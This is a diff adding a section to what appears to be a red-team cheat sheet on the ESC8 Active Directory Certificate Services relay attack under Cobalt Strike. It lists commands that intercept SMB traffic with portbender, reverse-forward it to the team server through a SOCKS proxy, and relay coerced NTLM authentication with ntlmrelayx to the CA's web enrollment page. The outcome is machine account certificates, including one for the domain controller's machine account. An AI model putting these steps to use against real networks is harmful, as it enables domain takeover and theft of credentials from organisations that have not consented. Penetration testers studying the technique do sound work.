@@ -143,9 +143,32 @@ certipy relay -template <template name> -ca <CA>
 certipy auth -pfx <pfx file> -dc-ip <DC IP>
 ```
 
+## ESC8 if CA is DC and using cobalt strike
 
+* If the CA is the DC then it is not possible to NTLM relay to itself. 
+* Try to NTLM relay to gain access to a machine configured for unconstrained delegation
 
+* Setup portbender, a reverse port forward and a socks proxy to capture traffic on 445 and redirect to 8445
 
+```
+portbender 445 8445
+rportfwd 8445 <IP of team server or localhost> 445
+socks 1080
+```
+
+* Run ntlmrelayx via proxychains and point to the web enrollment interface
+
+```
+proxychains ntlmrelayx.py -t http://<CA>/certsrv/certfnsh.asp -smb2support --adcs --no-http-server
+```
+
+* Coerce authentication from the target to the host you're proxying commands through
+* The output will contain the machine account certificate. 
+* Use the certificate with other attacks. 
+
+## ESC8 if CA is not  DC and using cobalt strike
+
+* Repeat same steps but the certificate will work against the machine account for the DC. 
 
 
 
